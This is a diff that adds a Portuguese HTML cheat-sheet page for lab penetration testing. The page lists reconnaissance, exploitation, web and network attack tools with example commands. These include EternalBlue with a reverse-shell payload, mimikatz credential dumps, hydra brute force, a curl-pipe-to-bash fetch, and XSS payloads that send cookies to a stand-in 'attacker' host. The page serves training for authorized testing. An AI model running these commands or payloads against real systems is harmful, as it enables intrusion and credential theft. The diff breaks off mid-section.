@@ -1,0 +1,703 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CyberOps Lab — Ataques Controlados</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&family=Rajdhani:wght@300;400;600&display=swap');
+
+  :root {
+    --bg: #050a0e;
+    --panel: #080f14;
+    --border: #0f2a1e;
+    --green: #00ff88;
+    --green-dim: #00cc6a;
+    --green-dark: #003d1f;
+    --red: #ff3355;
+    --yellow: #ffcc00;
+    --blue: #00aaff;
+    --text: #a0c8a8;
+    --text-dim: #4a7a5a;
+    --font-mono: 'Share Tech Mono', monospace;
+    --font-display: 'Orbitron', monospace;
+    --font-body: 'Rajdhani', sans-serif;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: var(--font-body);
+    font-size: 16px;
+    overflow-x: hidden;
+    cursor: crosshair;
+  }
+
+  body::before {
+    content: '';
+    position: fixed;
+    inset: 0;
+    background: repeating-linear-gradient(0deg, transparent, transparent 2px, rgba(0,255,136,0.015) 2px, rgba(0,255,136,0.015) 4px);
+    pointer-events: none;
+    z-index: 999;
+  }
+
+  body::after {
+    content: '';
+    position: fixed;
+    inset: 0;
+    background-image: linear-gradient(rgba(0,255,136,0.03) 1px, transparent 1px), linear-gradient(90deg, rgba(0,255,136,0.03) 1px, transparent 1px);
+    background-size: 40px 40px;
+    pointer-events: none;
+    z-index: 0;
+  }
+
+  header {
+    position: relative;
+    z-index: 10;
+    border-bottom: 1px solid var(--green-dark);
+    padding: 20px 40px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    background: linear-gradient(180deg, rgba(0,255,136,0.05) 0%, transparent 100%);
+  }
+
+  .logo {
+    font-family: var(--font-display);
+    font-size: 1.4rem;
+    font-weight: 900;
+    color: var(--green);
+    text-shadow: 0 0 20px rgba(0,255,136,0.5);
+    letter-spacing: 3px;
+  }
+
+  .logo span { color: var(--red); }
+
+  .status-bar {
+    display: flex;
+    gap: 20px;
+    font-family: var(--font-mono);
+    font-size: 0.75rem;
+    color: var(--text-dim);
+  }
+
+  .status-dot {
+    display: inline-block;
+    width: 8px; height: 8px;
+    border-radius: 50%;
+    background: var(--green);
+    box-shadow: 0 0 8px var(--green);
+    animation: pulse 2s infinite;
+    margin-right: 5px;
+  }
+
+  @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.3; } }
+
+  .warning-banner {
+    position: relative;
+    z-index: 10;
+    background: repeating-linear-gradient(45deg, rgba(255,51,85,0.08), rgba(255,51,85,0.08) 10px, transparent 10px, transparent 20px);
+    border-top: 1px solid rgba(255,51,85,0.3);
+    border-bottom: 1px solid rgba(255,51,85,0.3);
+    padding: 10px 40px;
+    font-family: var(--font-mono);
+    font-size: 0.75rem;
+    color: var(--red);
+    text-align: center;
+    letter-spacing: 2px;
+  }
+
+  .hero {
+    position: relative;
+    z-index: 10;
+    padding: 60px 40px 40px;
+    text-align: center;
+  }
+
+  .hero h1 {
+    font-family: var(--font-display);
+    font-size: clamp(2rem, 5vw, 3.5rem);
+    font-weight: 900;
+    color: var(--green);
+    text-shadow: 0 0 40px rgba(0,255,136,0.4);
+    letter-spacing: 4px;
+    line-height: 1.1;
+    margin-bottom: 15px;
+  }
+
+  .hero p {
+    font-size: 1.1rem;
+    color: var(--text-dim);
+    max-width: 600px;
+    margin: 0 auto 30px;
+    font-weight: 300;
+    letter-spacing: 1px;
+  }
+
+  .tags { display: flex; justify-content: center; gap: 10px; flex-wrap: wrap; }
+
+  .tag {
+    font-family: var(--font-mono);
+    font-size: 0.7rem;
+    padding: 4px 12px;
+    border: 1px solid var(--green-dark);
+    color: var(--green-dim);
+    letter-spacing: 1px;
+  }
+
+  .nav-tabs {
+    position: relative;
+    z-index: 10;
+    display: flex;
+    border-bottom: 1px solid var(--green-dark);
+    overflow-x: auto;
+    padding: 0 40px;
+    scrollbar-width: none;
+  }
+
+  .nav-tab {
+    font-family: var(--font-mono);
+    font-size: 0.8rem;
+    padding: 14px 24px;
+    border: none;
+    background: none;
+    color: var(--text-dim);
+    cursor: pointer;
+    letter-spacing: 1px;
+    border-bottom: 2px solid transparent;
+    transition: all 0.2s;
+    white-space: nowrap;
+  }
+
+  .nav-tab:hover { color: var(--green); }
+  .nav-tab.active { color: var(--green); border-bottom-color: var(--green); background: rgba(0,255,136,0.05); }
+
+  main {
+    position: relative;
+    z-index: 10;
+    padding: 40px;
+    max-width: 1200px;
+    margin: 0 auto;
+  }
+
+  .section { display: none; }
+  .section.active { display: block; }
+
+  .tools-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+    gap: 20px;
+    margin-bottom: 40px;
+  }
+
+  .tool-card {
+    border: 1px solid var(--green-dark);
+    background: var(--panel);
+    padding: 24px;
+    transition: all 0.3s;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .tool-card::before {
+    content: '';
+    position: absolute;
+    top: 0; left: 0;
+    width: 3px; height: 100%;
+    background: var(--green);
+    opacity: 0;
+    transition: opacity 0.3s;
+  }
+
+  .tool-card:hover { border-color: var(--green-dim); background: rgba(0,255,136,0.03); transform: translateY(-2px); box-shadow: 0 10px 30px rgba(0,0,0,0.4); }
+  .tool-card:hover::before { opacity: 1; }
+
+  .tool-header { display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 12px; }
+
+  .tool-name { font-family: var(--font-display); font-size: 1rem; font-weight: 700; color: var(--green); letter-spacing: 2px; }
+
+  .tool-badge { font-family: var(--font-mono); font-size: 0.65rem; padding: 3px 8px; border: 1px solid; letter-spacing: 1px; }
+
+  .badge-red { color: var(--red); border-color: rgba(255,51,85,0.3); background: rgba(255,51,85,0.05); }
+  .badge-yellow { color: var(--yellow); border-color: rgba(255,204,0,0.3); background: rgba(255,204,0,0.05); }
+  .badge-blue { color: var(--blue); border-color: rgba(0,170,255,0.3); background: rgba(0,170,255,0.05); }
+  .badge-green { color: var(--green); border-color: rgba(0,255,136,0.3); background: rgba(0,255,136,0.05); }
+
+  .tool-desc { font-size: 0.9rem; color: var(--text); line-height: 1.6; margin-bottom: 16px; font-weight: 300; }
+
+  .cmd-block {
+    background: #020608;
+    border: 1px solid var(--green-dark);
+    padding: 14px 16px;
+    font-family: var(--font-mono);
+    font-size: 0.78rem;
+    color: var(--green-dim);
+    margin-bottom: 10px;
+    overflow-x: auto;
+    white-space: pre;
+    line-height: 1.7;
+  }
+
+  .cmd-block .prompt { color: var(--text-dim); }
+  .cmd-block .cmd { color: var(--green); }
+  .cmd-block .flag { color: var(--yellow); }
+  .cmd-block .target { color: var(--blue); }
+  .cmd-block .comment { color: #2a5a3a; }
+
+  .cmd-label { font-family: var(--font-mono); font-size: 0.65rem; color: var(--text-dim); margin-bottom: 5px; letter-spacing: 1px; }
+
+  .phase-timeline { display: flex; flex-direction: column; gap: 16px; margin-bottom: 40px; }
+  .phase-item { display: grid; grid-template-columns: 80px 1fr; gap: 20px; align-items: start; }
+  .phase-num { font-family: var(--font-display); font-size: 2rem; font-weight: 900; color: var(--green-dark); text-align: center; line-height: 1; padding-top: 4px; }
+  .phase-content { border: 1px solid var(--green-dark); background: var(--panel); padding: 20px; }
+  .phase-title { font-family: var(--font-display); font-size: 0.85rem; color: var(--green); letter-spacing: 2px; margin-bottom: 8px; }
+  .phase-desc { font-size: 0.9rem; color: var(--text); line-height: 1.6; font-weight: 300; }
+
+  .section-title {
+    font-family: var(--font-display);
+    font-size: 1.1rem;
+    color: var(--green);
+    letter-spacing: 3px;
+    margin-bottom: 24px;
+    padding-bottom: 12px;
+    border-bottom: 1px solid var(--green-dark);
+    display: flex;
+    align-items: center;
+    gap: 12px;
+  }
+  .section-title::before { content: '//'; color: var(--text-dim); font-family: var(--font-mono); }
+
+  .lab-box { border: 1px solid var(--green-dark); background: var(--panel); padding: 24px; margin-bottom: 20px; }
+  .lab-box h3 { font-family: var(--font-display); font-size: 0.9rem; color: var(--yellow); letter-spacing: 2px; margin-bottom: 14px; }
+  .lab-box ul { list-style: none; display: flex; flex-direction: column; gap: 8px; }
+  .lab-box li { font-family: var(--font-mono); font-size: 0.82rem; color: var(--text); padding-left: 16px; position: relative; line-height: 1.5; }
+  .lab-box li::before { content: '→'; position: absolute; left: 0; color: var(--green-dim); }
+
+  .two-col { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; margin-bottom: 20px; }
+
+  ::-webkit-scrollbar { width: 4px; height: 4px; }
+  ::-webkit-scrollbar-track { background: var(--bg); }
+  ::-webkit-scrollbar-thumb { background: var(--green-dark); }
+
+  @keyframes glitch {
+    0%, 100% { text-shadow: 0 0 20px rgba(0,255,136,0.5); }
+    20% { text-shadow: -2px 0 var(--red), 2px 0 var(--blue); }
+    40% { text-shadow: 2px 0 var(--red), -2px 0 var(--blue); }
+  }
+  .logo:hover { animation: glitch 0.4s infinite; }
+
+  @media (max-width: 700px) {
+    .two-col { grid-template-columns: 1fr; }
+    header { padding: 15px 20px; flex-direction: column; gap: 10px; }
+    main { padding: 20px; }
+    .nav-tabs { padding: 0 10px; }
+    .hero { padding: 40px 20px 30px; }
+    .tools-grid { grid-template-columns: 1fr; }
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="logo">CYBER<span>OPS</span> LAB</div>
+  <div class="status-bar">
+    <span><span class="status-dot"></span>VPN ATIVO</span>
+    <span><span class="status-dot"></span>LAB ISOLADO</span>
+    <span style="color: var(--red);">⚠ USO ÉTICO ONLY</span>
+  </div>
+</header>
+
+<div class="warning-banner">
+  ⚠ AMBIENTE EXCLUSIVO PARA TESTES CONTROLADOS — USO EM SISTEMAS SEM AUTORIZAÇÃO É CRIME FEDERAL (Lei 12.737/2012) ⚠
+</div>
+
+<section class="hero">
+  <h1>ATAQUES CONTROLADOS<br>& PENTEST AVANÇADO</h1>
+  <p>Ferramentas, técnicas e metodologias para profissionais de segurança ofensiva em ambientes de laboratório.</p>
+  <div class="tags">
+    <span class="tag">KALI LINUX</span>
+    <span class="tag">METASPLOIT</span>
+    <span class="tag">NMAP</span>
+    <span class="tag">BURP SUITE</span>
+    <span class="tag">WIRESHARK</span>
+    <span class="tag">HYDRA</span>
+    <span class="tag">SQLMAP</span>
+  </div>
+</section>
+
+<nav class="nav-tabs">
+  <button class="nav-tab active" onclick="showSection('recon', this)">RECONHECIMENTO</button>
+  <button class="nav-tab" onclick="showSection('exploit', this)">EXPLORAÇÃO</button>
+  <button class="nav-tab" onclick="showSection('web', this)">WEB ATTACKS</button>
+  <button class="nav-tab" onclick="showSection('network', this)">NETWORK</button>
+  <button class="nav-tab" onclick="showSection('lab', this)">AMBIENTE LAB</button>
+</nav>
+
+<main>
+
+  <!-- RECONHECIMENTO -->
+  <div id="recon" class="section active">
+    <div class="section-title">FASE 1 — RECONHECIMENTO & ENUMERAÇÃO</div>
+    <div class="tools-grid">
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">NMAP</div>
+          <span class="tool-badge badge-blue">ESSENCIAL</span>
+        </div>
+        <div class="tool-desc">Scanner de rede mais usado no mundo. Detecta hosts, portas abertas, serviços e versões de SO via fingerprinting ativo e passivo.</div>
+        <div class="cmd-label">// Scan agressivo com detecção de versão e SO</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">nmap</span> <span class="flag">-A -sV -O -T4</span> <span class="target">192.168.1.0/24</span></div>
+        <div class="cmd-label">// Scan stealth SYN com scripts NSE</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">nmap</span> <span class="flag">-sS -sC -p-</span> <span class="target">10.0.0.5</span> <span class="flag">-oN</span> output.txt</div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">GOBUSTER</div>
+          <span class="tool-badge badge-yellow">DIR BRUTE</span>
+        </div>
+        <div class="tool-desc">Força bruta em diretórios e subdomínios web. Descobre endpoints ocultos, painéis admin e arquivos sensíveis não indexados.</div>
+        <div class="cmd-label">// Enumerar diretórios</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">gobuster dir</span> <span class="flag">-u</span> <span class="target">http://alvo.lab</span> <span class="flag">-w</span> /usr/share/wordlists/dirb/big.txt</div>
+        <div class="cmd-label">// Enumerar subdomínios via DNS</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">gobuster dns</span> <span class="flag">-d</span> <span class="target">alvo.lab</span> <span class="flag">-w</span> subdomains.txt</div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">ENUM4LINUX</div>
+          <span class="tool-badge badge-blue">SMB / SAMBA</span>
+        </div>
+        <div class="tool-desc">Enumera informações de sistemas Windows via SMB: usuários, grupos, compartilhamentos, políticas de senha e membros de domínio.</div>
+        <div class="cmd-label">// Enumeração completa</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">enum4linux</span> <span class="flag">-a</span> <span class="target">192.168.1.10</span></div>
+        <div class="cmd-label">// Listar compartilhamentos</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">smbclient</span> <span class="flag">-L</span> <span class="target">\\192.168.1.10</span> <span class="flag">-N</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">THEHARVERSTER</div>
+          <span class="tool-badge badge-green">OSINT</span>
+        </div>
+        <div class="tool-desc">Coleta e-mails, subdomínios, hosts e IPs a partir de fontes públicas. Essencial para reconhecimento passivo e mapeamento de superfície externa.</div>
+        <div class="cmd-label">// OSINT via múltiplas fontes</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">theHarvester</span> <span class="flag">-d</span> <span class="target">alvo.com</span> <span class="flag">-b all -l 500</span></div>
+      </div>
+
+    </div>
+
+    <div class="section-title">METODOLOGIA — KILL CHAIN</div>
+    <div class="phase-timeline">
+      <div class="phase-item">
+        <div class="phase-num">01</div>
+        <div class="phase-content">
+          <div class="phase-title">RECONHECIMENTO PASSIVO</div>
+          <div class="phase-desc">Coleta sem interação com o alvo: OSINT, Shodan, Censys, Google Dorks, WHOIS, DNS, LinkedIn. Objetivo: mapear ativos sem gerar alertas.</div>
+        </div>
+      </div>
+      <div class="phase-item">
+        <div class="phase-num">02</div>
+        <div class="phase-content">
+          <div class="phase-title">RECONHECIMENTO ATIVO</div>
+          <div class="phase-desc">Interação direta: port scanning, banner grabbing, fingerprinting de serviços, enumeração de usuários, compartilhamentos e versões vulneráveis.</div>
+        </div>
+      </div>
+      <div class="phase-item">
+        <div class="phase-num">03</div>
+        <div class="phase-content">
+          <div class="phase-title">MAPEAMENTO DA SUPERFÍCIE DE ATAQUE</div>
+          <div class="phase-desc">Identificação de vetores exploráveis: portas abertas, versões desatualizadas, configurações incorretas, credenciais padrão, endpoints expostos.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- EXPLORAÇÃO -->
+  <div id="exploit" class="section">
+    <div class="section-title">FASE 2 — EXPLORAÇÃO & PÓS-EXPLORAÇÃO</div>
+    <div class="tools-grid">
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">METASPLOIT</div>
+          <span class="tool-badge badge-red">FRAMEWORK</span>
+        </div>
+        <div class="tool-desc">Framework de exploração mais completo. Possui milhares de exploits, payloads, encoders e módulos de pós-exploração. Base do pentest moderno.</div>
+        <div class="cmd-label">// Exploração EternalBlue (MS17-010)</div>
+        <div class="cmd-block"><span class="prompt">msf6> </span><span class="cmd">use</span> exploit/windows/smb/ms17_010_eternalblue
+<span class="prompt">msf6> </span><span class="cmd">set</span> RHOSTS <span class="target">192.168.1.50</span>
+<span class="prompt">msf6> </span><span class="cmd">set</span> PAYLOAD windows/x64/meterpreter/reverse_tcp
+<span class="prompt">msf6> </span><span class="cmd">run</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">METERPRETER</div>
+          <span class="tool-badge badge-red">PÓS-EXPLOIT</span>
+        </div>
+        <div class="tool-desc">Shell avançado do Metasploit. Executa em memória (fileless), sem gravar no disco. Permite dump de credenciais, escalada de privilégio e pivoting.</div>
+        <div class="cmd-label">// Comandos pós-exploração</div>
+        <div class="cmd-block"><span class="prompt">meterpreter> </span><span class="cmd">getsystem</span>       <span class="comment"># escalada de privilégio</span>
+<span class="prompt">meterpreter> </span><span class="cmd">hashdump</span>       <span class="comment"># dump de hashes NTLM</span>
+<span class="prompt">meterpreter> </span><span class="cmd">run post/multi/recon/local_exploit_suggester</span>
+<span class="prompt">meterpreter> </span><span class="cmd">portfwd add -l 3389 -p 3389 -r</span> <span class="target">192.168.1.51</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">JOHN THE RIPPER</div>
+          <span class="tool-badge badge-yellow">HASH CRACK</span>
+        </div>
+        <div class="tool-desc">Cracking de senhas offline. Suporta centenas de formatos: MD5, SHA, NTLM, bcrypt. Usa wordlists, ataques de regras e incremental.</div>
+        <div class="cmd-label">// Crack com wordlist e regras</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">john</span> <span class="flag">--wordlist=</span>/usr/share/wordlists/rockyou.txt hashes.txt
+<span class="prompt">root@kali:~# </span><span class="cmd">john</span> <span class="flag">--format=</span>NT <span class="flag">--rules</span> hashes.txt
+<span class="prompt">root@kali:~# </span><span class="cmd">john</span> <span class="flag">--show</span> hashes.txt</div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">HYDRA</div>
+          <span class="tool-badge badge-red">BRUTE FORCE</span>
+        </div>
+        <div class="tool-desc">Força bruta em serviços de autenticação online: SSH, FTP, HTTP, RDP, SMB, MySQL, PostgreSQL e dezenas de outros protocolos.</div>
+        <div class="cmd-label">// Ataque a SSH</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">hydra</span> <span class="flag">-l</span> admin <span class="flag">-P</span> rockyou.txt <span class="target">ssh://192.168.1.10</span> <span class="flag">-t 4 -V</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">MIMIKATZ</div>
+          <span class="tool-badge badge-red">CREDENTIAL DUMP</span>
+        </div>
+        <div class="tool-desc">Extração de credenciais da memória do Windows (LSASS). Obtém senhas em plaintext, hashes NTLM e tickets Kerberos para Pass-the-Hash/Ticket.</div>
+        <div class="cmd-label">// Dump de credenciais</div>
+        <div class="cmd-block"><span class="prompt">mimikatz# </span><span class="cmd">privilege::debug</span>
+<span class="prompt">mimikatz# </span><span class="cmd">sekurlsa::logonpasswords</span>
+<span class="prompt">mimikatz# </span><span class="cmd">lsadump::sam</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">LINPEAS / WINPEAS</div>
+          <span class="tool-badge badge-yellow">PRIVESC</span>
+        </div>
+        <div class="tool-desc">Scripts de enumeração para escalada de privilégio local em Linux e Windows. Detecta misconfigs, SUID, serviços vulneráveis e senhas expostas.</div>
+        <div class="cmd-label">// Executar após acesso inicial</div>
+        <div class="cmd-block"><span class="prompt">victim:~$ </span><span class="cmd">curl</span> <span class="target">http://seu-lab/linpeas.sh</span> <span class="flag">| bash</span></div>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- WEB ATTACKS -->
+  <div id="web" class="section">
+    <div class="section-title">ATAQUES WEB — OWASP TOP 10</div>
+    <div class="tools-grid">
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">BURP SUITE</div>
+          <span class="tool-badge badge-red">WEB PROXY</span>
+        </div>
+        <div class="tool-desc">Proxy interceptador para análise e manipulação de requisições HTTP/HTTPS. Possui scanner, fuzzer, Intruder, Repeater e Sequencer integrados.</div>
+        <div class="cmd-label">// Fluxo típico</div>
+        <div class="cmd-block"><span class="comment"># 1. Proxy: 127.0.0.1:8080 no navegador</span>
+<span class="comment"># 2. Intercept ON → capturar requisição</span>
+<span class="comment"># 3. Send to Repeater → modificar e reenviar</span>
+<span class="comment"># 4. Send to Intruder → fuzzing / brute-force</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">SQLMAP</div>
+          <span class="tool-badge badge-red">SQL INJECTION</span>
+        </div>
+        <div class="tool-desc">Automação de detecção e exploração de SQL Injection. Suporta MySQL, PostgreSQL, MSSQL, Oracle. Extrai dados, arquivos e executa comandos OS.</div>
+        <div class="cmd-label">// Teste e dump completo</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">sqlmap</span> <span class="flag">-u</span> <span class="target">"http://alvo.lab/item?id=1"</span> <span class="flag">--dbs</span>
+<span class="prompt">root@kali:~# </span><span class="cmd">sqlmap</span> <span class="flag">-u</span> <span class="target">"http://alvo.lab/item?id=1"</span> <span class="flag">-D</span> app <span class="flag">--tables --dump</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">XSS — PAYLOADS</div>
+          <span class="tool-badge badge-yellow">REFLECTED / STORED</span>
+        </div>
+        <div class="tool-desc">Cross-Site Scripting para injeção de JS malicioso. Usado em roubo de cookies de sessão, keylogging e redirecionamento de vítimas.</div>
+        <div class="cmd-label">// Payloads de bypass progressivos</div>
+        <div class="cmd-block"><span class="comment"># Básico</span>
+<span class="target">&lt;script&gt;document.location='http://attacker/?c='+document.cookie&lt;/script&gt;</span>
+<span class="comment"># Bypass via evento</span>
+<span class="target">&lt;img src=x onerror=fetch('http://attacker/?c='+btoa(document.cookie))&gt;</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">FFUF</div>
+          <span class="tool-badge badge-blue">WEB FUZZER</span>
+        </div>
+        <div class="tool-desc">Fuzzer web ultrarrápido em Go. Ideal para fuzzing de parâmetros, headers, vhosts e descoberta de endpoints ocultos.</div>
+        <div class="cmd-label">// Fuzzing de diretórios e parâmetros</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">ffuf</span> <span class="flag">-u</span> <span class="target">"http://alvo.lab/FUZZ"</span> <span class="flag">-w</span> big.txt <span class="flag">-e .php,.bak</span>
+<span class="prompt">root@kali:~# </span><span class="cmd">ffuf</span> <span class="flag">-u</span> <span class="target">"http://alvo.lab/?FUZZ=test"</span> <span class="flag">-w</span> params.txt <span class="flag">-mc 200</span></div>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- NETWORK -->
+  <div id="network" class="section">
+    <div class="section-title">ATAQUES DE REDE & WIRELESS</div>
+    <div class="tools-grid">
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">WIRESHARK</div>
+          <span class="tool-badge badge-blue">PACKET CAPTURE</span>
+        </div>
+        <div class="tool-desc">Analisador de pacotes em tempo real. Captura e filtra tráfego HTTP, DNS, FTP, credenciais e dados de sessão em redes não criptografadas.</div>
+        <div class="cmd-label">// Captura e filtragem via tshark</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">tshark</span> <span class="flag">-i eth0 -w</span> captura.pcap
+<span class="prompt">root@kali:~# </span><span class="cmd">tshark</span> <span class="flag">-r</span> captura.pcap <span class="flag">-Y</span> <span class="target">"http.request.method == POST"</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">ARPSPOOF / ETTERCAP</div>
+          <span class="tool-badge badge-red">ARP MITM</span>
+        </div>
+        <div class="tool-desc">Man-in-the-Middle via ARP Poisoning. Redireciona tráfego entre hosts para interceptação de credenciais em LANs.</div>
+        <div class="cmd-label">// ARP Spoofing bidirecional</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">echo 1 &gt;</span> /proc/sys/net/ipv4/ip_forward
+<span class="prompt">root@kali:~# </span><span class="cmd">arpspoof</span> <span class="flag">-i eth0 -t</span> <span class="target">192.168.1.5 192.168.1.1</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">AIRCRACK-NG</div>
+          <span class="tool-badge badge-yellow">WI-FI AUDIT</span>
+        </div>
+        <div class="tool-desc">Suite completa para auditoria de redes Wi-Fi. Captura handshakes WPA2, realiza deauth attacks e quebra senhas via dicionário.</div>
+        <div class="cmd-label">// Captura e crack de WPA2</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">airmon-ng start</span> wlan0
+<span class="prompt">root@kali:~# </span><span class="cmd">airodump-ng</span> <span class="flag">-c 6 --bssid</span> <span class="target">AA:BB:CC:DD:EE:FF</span> <span class="flag">-w</span> cap wlan0mon
+<span class="prompt">root@kali:~# </span><span class="cmd">aircrack-ng</span> cap*.cap <span class="flag">-w</span> rockyou.txt</div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">RESPONDER</div>
+          <span class="tool-badge badge-red">CREDENTIAL THEFT</span>
+        </div>
+        <div class="tool-desc">Captura credenciais em redes Windows via LLMNR/NBT-NS poisoning. Extremamente eficaz em ambientes corporativos mal configurados.</div>
+        <div class="cmd-label">// Captura passiva de hashes NTLMv2</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">responder</span> <span class="flag">-I eth0 -rdwv</span>
+<span class="comment"># Hashes em /usr/share/responder/logs/</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">HASHCAT</div>
+          <span class="tool-badge badge-yellow">GPU CRACK</span>
+        </div>
+        <div class="tool-desc">Cracking de hashes via GPU. Muito mais rápido que John para força bruta. Suporta WPA2, NTLM, MD5, SHA, bcrypt e centenas de outros modos.</div>
+        <div class="cmd-label">// Crack de NTLMv2</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">hashcat</span> <span class="flag">-m 5600</span> hashes.txt rockyou.txt <span class="flag">--force</span>
+<span class="comment"># -m 5600 = NTLMv2 | -m 22000 = WPA2</span></div>
+      </div>
+
+      <div class="tool-card">
+        <div class="tool-header">
+          <div class="tool-name">CRACKMAPEXEC</div>
+          <span class="tool-badge badge-red">AD PENTEST</span>
+        </div>
+        <div class="tool-desc">Swiss Army Knife para pentest em Active Directory. Testa credenciais, enumera usuários/grupos e executa comandos remotos em massa.</div>
+        <div class="cmd-label">// Operações em domínio Windows</div>
+        <div class="cmd-block"><span class="prompt">root@kali:~# </span><span class="cmd">crackmapexec</span> smb <span class="target">192.168.1.0/24</span> <span class="flag">-u</span> admin <span class="flag">-p</span> Password123
+<span class="prompt">root@kali:~# </span><span class="cmd">crackmapexec</span> smb <span class="target">192.168.1.10</span> <span class="flag">--sam</span></div>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- LAB -->
+  <div id="lab" class="section">
+    <div class="section-title">CONFIGURAÇÃO DO AMBIENTE DE LAB</div>
+
+    <div class="two-col">
+      <div class="lab-box">
+        <h3>⚙ PLATAFORMAS VULNERÁVEIS</h3>
+        <ul>
+          <li>Metasploitable 2 / 3 — Linux e Windows propositalmente vulneráveis</li>
+          <li>DVWA (Damn Vulnerable Web App) — Cobertura completa OWASP Top 10</li>
+          <li>VulnHub — Máquinas CTF para download e prática local</li>
+          <li>HackTheBox — Plataforma online com labs e máquinas reais</li>
+          <li>TryHackMe — Trilhas guiadas do básico ao avançado</li>
+          <li>OffSec Proving Grounds — Labs oficiais para prep OSCP</li>
+        </ul>
+      </div>
+      <div class="lab-box">
+        <h3>🔧 INFRAESTRUTURA RECOMENDADA</h3>
+        <ul>
+          <li>Hypervisor: VirtualBox (gratuito) ou VMware Workstation Pro</li>
+          <li>Atacante: Kali Linux 2024.x — atualizar antes de cada lab</li>
+          <li>Alvo: Metasploitable 2, Windows Server 2008 R2</li>
+          <li>Rede: Host-Only adaptador isolado — NUNCA bridged em produção</li>
+          <li>Snapshot obrigatório antes de cada fase de ataque</li>
+          <li>Logging ativo: script -a pentest_log.txt</li>
+        </ul>
+      </div>
+    </div>
+
+    <div class="lab-box">
+      <h3>📋 CHECKLIST PRÉ-PENTEST (ROE)</h3>
+      <ul>
+        <li>Escopo definido: IPs e sistemas autorizados em contrato</li>
+        <li>Autorização escrita assinada pelo responsável legal do sistema</li>
+        <li>Janela de testes acordada com data/hora de início e encerramento</li>
+        <li>Procedimento de escalonamento para incidentes críticos</li>
+        <li>Ambiente completamente isolado da rede de produção</li>
+        <li>Logging completo de todos os comandos executados</li>
+      </ul>
+    </div>
+
+    <div class="section-title">TRILHA DE CERTIFICAÇÕES OFENSIVAS</div>
+    <div class="tools-grid">
+      <div class="tool-card">
+        <div class="tool-header"><div class="tool-name">eJPT</div><span class="tool-badge badge-green">ENTRY</span></div>
+        <div class="tool-desc">eLearnSecurity Junior Penetration Tester. Primeira certificação prática reconhecida. Foco em fundamentos de pentest e redes.</div>
+      </div>
+      <div class="tool-card">
+        <div class="tool-header"><div class="tool-name">OSCP</div><span class="tool-badge badge-yellow">INTERMEDIÁRIO</span></div>
+        <div class="tool-desc">Offensive Security Certified Professional. O padrão ouro da indústria. Exame de 24h totalmente prático — exploração real de máquinas.</div>
+      </div>
+      <div class="tool-card">
+        <div class="tool-header"><div class="tool-name">CRTO / CRTE</div><span class="tool-badge badge-red">AVANÇADO</span></div>
+        <div class="tool-desc">Certified Red Team Operator/Expert. Active Directory, C2 frameworks e evasão de EDR/AV modernos.</div>
+      </div>
+      <div class="tool-card">
+        <div class="tool-header"><div class="tool-name">OSEP / OSED</div><span class="tool-badge badge-red">EXPERT</span></div>
